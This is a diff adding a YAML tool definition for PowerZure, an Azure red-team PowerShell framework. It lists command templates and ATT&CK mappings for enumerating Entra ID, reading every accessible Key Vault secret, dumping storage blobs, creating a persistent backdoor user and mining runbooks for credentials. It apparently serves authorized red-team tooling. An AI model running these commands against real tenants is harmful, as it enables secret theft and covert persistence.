@@ -1,0 +1,51 @@
+name: powerzure
+purpose: PowerZure — Azure red team PowerShell framework for post-compromise enumeration, privilege escalation, lateral movement, and persistence in Azure/Entra ID.
+binary: pwsh
+platform: windows
+invocations:
+  - description: Import module
+    template: "Import-Module PowerZure.ps1"
+    example: "Import-Module PowerZure.ps1"
+  - description: Show current Azure context (auth target)
+    template: "Get-AzureTarget"
+    example: "Get-AzureTarget"
+  - description: Enumerate all Azure RBAC role assignments
+    template: "Get-AzureRoleAssignment"
+    example: "Get-AzureRoleAssignment"
+  - description: Enumerate users in Entra ID (Azure AD)
+    template: "Get-AzureADUser"
+    example: "Get-AzureADUser"
+  - description: Enumerate application registrations and service principals
+    template: "Get-AzureADServicePrincipal"
+    example: "Get-AzureADServicePrincipal"
+  - description: List Key Vaults visible to the current identity
+    template: "Get-AzureKeyVault"
+    example: "Get-AzureKeyVault"
+  - description: Read all accessible Key Vault secrets/keys/certs
+    template: "Get-AzureKeyVaultContent -VaultName {vault}"
+    example: "Get-AzureKeyVaultContent -VaultName TargetVault"
+  - description: Enumerate storage accounts and dump readable blobs
+    template: "Get-AzureStorageContent"
+    example: "Get-AzureStorageContent"
+  - description: Create a persistent backdoor user in Entra ID
+    template: "New-AzureBackdoor -Username {user} -Password {pass}"
+    example: "New-AzureBackdoor -Username backdoor@target.com -Password P@ssw0rd123"
+  - description: Read Automation runbook code (look for credential material / priv-esc paths)
+    template: "Get-AzureRunbookContent -ResourceGroup {rg} -AutomationAccount {aa}"
+    example: "Get-AzureRunbookContent -ResourceGroup ProdRG -AutomationAccount AutomationAcct"
+output_parsing: |
+  Returns PowerShell objects. Key indicators: Role assignments with * or Owner/Contributor on high-value resources,
+  secrets/certificates in app registrations, publicly accessible storage, automation accounts with elevated permissions.
+attack_technique_ids:
+  - T1078.004   # Valid Accounts: Cloud Accounts
+  - T1136.003   # Create Account: Cloud Account
+  - T1087.004   # Account Discovery: Cloud Account
+  - T1530       # Data from Cloud Storage Object
+  - T1552.001   # Credentials in Files (secrets in code/repos)
+  - T1484.002   # Domain Policy Modification: Trust Modification
+notes: |
+  Install: git clone https://github.com/hausec/PowerZure
+  Requires: Az PowerShell module (Install-Module Az -Force) and active az login session.
+  Docs: https://powerzure.readthedocs.io
+  Windows only — requires PowerShell with Az module.
+  AUTHORIZED USE ONLY — most functions create audit log entries in Azure.
